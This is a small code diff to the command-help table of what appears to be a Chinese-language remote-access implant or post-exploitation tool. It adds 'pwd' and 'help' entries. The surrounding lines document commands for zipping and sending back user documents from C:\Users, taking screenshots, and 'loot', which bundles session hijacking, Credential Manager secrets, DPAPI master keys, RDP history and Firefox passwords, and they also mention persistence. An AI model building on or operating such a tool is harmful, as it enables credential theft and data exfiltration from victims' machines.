@@ -78,6 +78,8 @@ CMD_HELP = [
      "按通配符批量打包成 zip 回传，分号分隔多个模式",
      "grab patterns=*.docx;*.xlsx root=C:\\Users"),
     ("侦察", "screenshot", "screenshot", "截屏（需 PIL）", "screenshot"),
+    ("侦察", "pwd", "pwd", "显示当前工作目录", "pwd"),
+    ("侦察", "help", "help [命令]", "命令参考；带命令名只看那一条", "help persist"),
 
     ("凭据", "loot", "loot [what=all|session|cred|dpapi|rdp|firefox] [session=] [dest=] [show=true]",
      "后渗透打包：会话劫持 / 凭据管理器 / DPAPI 主密钥 / RDP 历史 / Firefox 密码",
